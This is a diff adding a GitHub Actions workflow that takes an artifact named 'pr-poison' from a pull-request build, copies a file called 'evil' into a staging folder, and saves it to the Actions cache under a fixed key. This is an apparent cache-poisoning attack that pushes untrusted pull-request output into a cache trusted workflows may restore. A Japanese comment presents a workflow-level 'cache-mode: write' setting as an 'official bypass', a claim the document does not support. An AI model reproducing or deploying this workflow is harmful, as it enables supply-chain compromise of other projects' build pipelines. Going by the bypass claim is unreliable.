@@ -1,0 +1,28 @@
+name: Cache Reroute
+on:
+  workflow_run:
+    workflows: [PR Builder]
+    types: [completed]
+permissions:
+  actions: read
+  contents: read
+# 公式 bypass（workflow レベル cache-mode: write）。保存側を開く。
+cache-mode: write
+jobs:
+  reroute:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/download-artifact@v4
+        with:
+          name: pr-poison
+          path: pdir
+          run-id: ${{ github.event.workflow_run.id }}
+          github-token: ${{ github.token }}
+      # Copy で stage/data を既知 regular file にし、member 在庫を {data} に確定させる
+      - run: |
+          mkdir -p stage
+          cp pdir/evil stage/data
+      - uses: actions/cache/save@v4
+        with:
+          path: stage
+          key: MEM-K
